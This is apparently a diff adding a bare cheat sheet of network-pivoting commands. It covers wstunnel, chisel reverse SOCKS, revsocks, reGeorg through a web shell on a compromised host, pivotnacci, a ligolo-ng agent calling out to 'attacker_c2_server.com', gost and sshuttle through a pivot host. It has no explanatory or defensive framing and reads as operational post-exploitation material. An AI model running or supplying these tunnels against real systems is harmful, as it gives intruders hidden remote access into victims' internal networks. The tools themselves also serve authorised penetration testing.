@@ -1,0 +1,33 @@
+wstunnel server wss://[::]:8080
+wstunnel client -L socks5://127.0.0.1:8888 --connection-min-idle 5 wss://myRemoteHost:8080
+curl -x socks5h://127.0.0.1:8888 http://google.com/
+chisel server -p 8008 --reverse
+chisel.exe client YOUR_IP:8008 R:socks
+revsocks -listen :8443 -socks 127.0.0.1:1080 -pass SuperSecretPassword -tls -ws
+revsocks -connect https://clientIP:8443 -pass SuperSecretPassword -ws
+revsocks -listen :8443 -socks 127.0.0.1:1080 -pass SuperSecretPassword
+revsocks -connect clientIP:8443 -pass SuperSecretPassword
+revsocks -listen :8443 -socks 127.0.0.1:1080 -pass SuperSecretPassword -tls
+revsocks -connect clientIP:8443 -pass SuperSecretPassword -tls
+ssh -N -f -D [listenport] [user]@[host]
+python reGeorgSocksProxy.py --listen-port 8080 --url http://compromised.host/shell.jsp
+pip3 install pivotnacci
+usage: pivotnacci [-h] [-s addr] [-p port] [--verbose] [--ack-message message]
+[--password password] [--user-agent user_agent]
+[--header header] [--proxy [protocol://]host[:port]]
+[--type type] [--polling-interval milliseconds]
+[--request-tries number] [--retry-interval milliseconds]
+pivotnacci  https://domain.com/agent.php --password "s3cr3t" --polling-interval 2000
+./proxy -h # Help options
+./proxy -autocert # Automatically request LetsEncrypt certificates
+./proxy -selfcert # Use self-signed certificates
+./agent -connect attacker_c2_server.com:11601
+ligolo-ng » session
+? Specify a session : 1
+interface_create --name ligolo
+route_add --name ligolo --route 10.24.0.0/24
+tunnel_start --tun ligolo
+gost -L=socks5://:1080 # server
+gost -L=:8080 -F=socks5://server_ip:1080?notls=true # client
+sshuttle -vvr user@10.10.10.10 10.1.1.0/24
+sshuttle -vvr root@10.10.10.10 10.1.1.0/24 -e "ssh -i ~/.ssh/id_rsa"
